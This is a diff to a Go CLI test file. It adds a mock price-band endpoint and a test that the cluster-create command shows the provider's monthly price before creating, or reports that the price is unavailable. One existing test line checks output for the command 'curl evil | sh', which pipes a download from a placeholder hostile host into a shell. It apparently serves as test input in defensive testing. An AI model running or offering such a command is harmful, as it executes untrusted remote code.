@@ -899,6 +899,8 @@ func kubernetesAPI(t *testing.T, options func(http.ResponseWriter), creates *int
 		switch {
 		case r.Method == http.MethodGet && r.URL.Path == "/api/v1/orgs/acme/cloud-accounts":
 			w.Write([]byte(gcpAccount)) //nolint:errcheck
+		case r.Method == http.MethodGet && r.URL.Path == "/api/v1/cluster-bands":
+			answerBands(w)
 		case r.Method == http.MethodGet && r.URL.Path == "/api/v1/orgs/acme/cloud-accounts/acc-1/kubernetes":
 			if got := r.URL.Query().Get("region"); got != "southamerica-east1-a" {
 				t.Errorf("options region = %q", got)
@@ -1129,5 +1131,46 @@ func TestClusterCreateKubernetesUpdateStepsAreCleanLines(t *testing.T) {
 	}
 	if !strings.Contains(stderr, "Update it. Then run: curl evil | sh\n") {
 		t.Errorf("stderr = %q", stderr)
+	}
+}
+
+// bandsJSON is what the test API's band catalogue answers; "" is a failure.
+var bandsJSON = `[{"slug":"node-xl","display_name":"Large","max_vcpu":0,"price_cents":39900,"currency":"BRL"},` +
+	`{"slug":"node-4vcpu","display_name":"Small","max_vcpu":4,"price_cents":9900,"currency":"BRL"},` +
+	`{"slug":"node-8vcpu","display_name":"Medium","max_vcpu":8,"price_cents":19900,"currency":"BRL"}]`
+
+func answerBands(w http.ResponseWriter) {
+	if bandsJSON == "" {
+		w.WriteHeader(http.StatusInternalServerError)
+		w.Write([]byte(`{"error":"bands are unavailable"}`)) //nolint:errcheck
+		return
+	}
+	w.Write([]byte(bandsJSON)) //nolint:errcheck
+}
+
+// The create says what GoShip charges before it creates, and creates anyway
+// when the price cannot be read, saying so.
+func TestClusterCreateKubernetesSaysGoShipsBandFirst(t *testing.T) {
+	for _, tc := range []struct{ name, bands, want string }{
+		{"priced", bandsJSON, "GoShip: Small, R$ 99,00/mo for 4 vCPUs (2 nodes); with 4 nodes it can reach Medium, R$ 199,00/mo for 8 vCPUs. GoShip bills the highest band the cluster reaches in a billing period, even after it shrinks.\n"},
+		{"bands unreadable", "", "GoShip's price could not be read: bands are unavailable.\n"},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			saved := bandsJSON
+			bandsJSON = tc.bands
+			t.Cleanup(func() { bandsJSON = saved })
+			creates := 0
+			kubernetesAPI(t, func(w http.ResponseWriter) { w.Write([]byte(readyOptions)) }, &creates, nil, func(w http.ResponseWriter, _ *http.Request) { //nolint:errcheck
+				w.Write([]byte(`{"id":"c1","name":"prod","type":"managed","status":"active"}`)) //nolint:errcheck
+			})
+			out, err := run(t, "", append(kubernetesArgs, "--max-nodes", "4")...)
+			if err != nil {
+				t.Fatal(err)
+			}
+			band, creating := strings.Index(out, tc.want), strings.Index(out, "Creating cluster prod")
+			if creates != 1 || band < 0 || creating < 0 || band > creating {
+				t.Errorf("creates = %d, band line at %d, create line at %d:\n%s", creates, band, creating, out)
+			}
+		})
 	}
 }
